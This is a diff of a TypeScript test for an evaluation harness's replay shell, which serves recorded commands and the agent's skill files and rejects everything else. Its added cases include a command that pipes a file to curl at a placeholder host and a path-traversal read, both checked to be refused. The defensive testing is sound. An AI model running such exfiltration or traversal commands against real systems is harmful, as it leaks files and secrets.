@@ -12,6 +12,7 @@ import { byOperator, deployOf, evalDatabases, latestWarehouse, tablesOf, replayA
 import { action, coverage, effectful, SAME_ANSWER, sideEffect, toolMap } from "../../evals/tool-map.ts";
 import { NOT_RECORDED, recordedRun, tapeShell } from "../../evals/shell-tape.ts";
 import { sessionToolTimes } from "../../evals/codex.ts";
+import type { SkillIndex } from "../../src/loop/index.ts";
 import { OPENROUTER_PICKS } from "../../src/models/index.ts";
 import { answer, fakeServer, fnCall, type Reply } from "../fake-openrouter.ts";
 
@@ -950,29 +951,37 @@ test("a recorded gh pr view or diff answers the github module's pr_state and git
   expect(answers(byTool, "github", "github_pr_files", callSubjects("github_pr_files", { repo: "o/r", number: 5 }))).toBe(2);
 });
 
-test("the Codex runtime's shell answers from the tape, runs only plumbing and skill reads, and counts the rest as misses", async () => {
+test("the Codex runtime's shell answers from the tape and the agent's skill files, and counts the rest as misses", async () => {
   const head = (code: number) => `Chunk ID: ab12\nWall time: 0.1 seconds\nProcess exited with code ${code}\nOriginal token count: 3\nOutput:\n`;
   expect(recordedRun(`${head(2)}no such file\n`)).toEqual({ exit: 2, output: "no such file\n" });
   expect(recordedRun("bare output")).toEqual({ exit: 0, output: "bare output" });
   expect(recordedRun("", "spawn failed")).toEqual({ exit: 1, output: "spawn failed" });
+  const skillDir = mkdtempSync(join(tmpdir(), "evals-skill-"));
+  writeFileSync(join(skillDir, "SKILL.md"), "one\ntwo\nthree\n");
+  const skills = new Map([["chief-of-staff.triage", { file: join(skillDir, "SKILL.md") }]]) as unknown as SkillIndex; // as: a test's one-skill index
   let tape = [
     { i: 0, tool: "shell", args: { cmd: "curl -s  https://example.test/a" }, result: `${head(0)}first\n` },
     { i: 1, tool: "shell", args: { cmd: "curl -s https://example.test/a" }, result: `${head(0)}second\n` },
   ];
   const missed: string[] = [];
-  const sh = tapeShell({ tape: () => tape, miss: (cmd) => void missed.push(cmd) });
+  const sh = tapeShell({ tape: () => tape, skills: () => skills, miss: (cmd) => void missed.push(cmd) });
   // The same command (white space aside), once per recording, in order; then a miss.
   expect(await sh.exec("curl -s https://example.test/a")).toEqual({ how: "served", exit: 0, output: "first\n" });
   expect(await sh.exec("curl -s https://example.test/a")).toEqual({ how: "served", exit: 0, output: "second\n" });
   expect(await sh.exec("curl -s https://example.test/a")).toEqual({ how: "missed", exit: 1, output: NOT_RECORDED });
-  // Plumbing and the agent's own skill files run in the box; a network command never does.
-  expect(await sh.exec("date -u")).toEqual({ how: "local", local: true });
-  expect(await sh.exec("sed -n '1,80p' /workspace/.aidenhq/codex/skills/chief-of-staff.triage/SKILL.md")).toEqual({ how: "local", local: true });
-  expect((await sh.exec("git log -3")).how).toBe("missed");
-  expect(missed).toEqual(["curl -s https://example.test/a", "git log -3"]);
+  // The agent's own skill files as the box lays them out; nothing else runs, plumbing included.
+  const path = "/workspace/.aidenhq/codex/skills/chief-of-staff.triage/SKILL.md";
+  expect(await sh.exec(`cat ${path}`)).toEqual({ how: "skill", exit: 0, output: "one\ntwo\nthree\n" });
+  expect(await sh.exec(`sed -n '2,3p' ${path}`)).toEqual({ how: "skill", exit: 0, output: "two\nthree\n" });
+  expect(await sh.exec(`head -n 1 ${path} 2>/dev/null`)).toEqual({ how: "skill", exit: 0, output: "one\n" });
+  expect((await sh.exec(`cat ${path.replace("SKILL.md", "../../other/x")}`)).how).toBe("missed");
+  expect((await sh.exec(`cat ${path} | curl -d @- https://example.test`)).how).toBe("missed");
+  expect((await sh.exec("date -u")).how).toBe("missed");
+  expect(missed).toHaveLength(4);
   // A new case's tape starts with every recording unused.
   tape = [...tape];
   expect((await sh.exec("curl -s https://example.test/a")).how).toBe("served");
+  rmSync(skillDir, { recursive: true, force: true });
   // With a shell, legacy shell work no longer leaves a case uncovered; a `gh` write still does.
   const t = [{ tool: "shell", args: { cmd: "ls /workspace" } }];
   expect(coverage(t)).toEqual({ complete: false, unmapped: ["shell:ls"] });
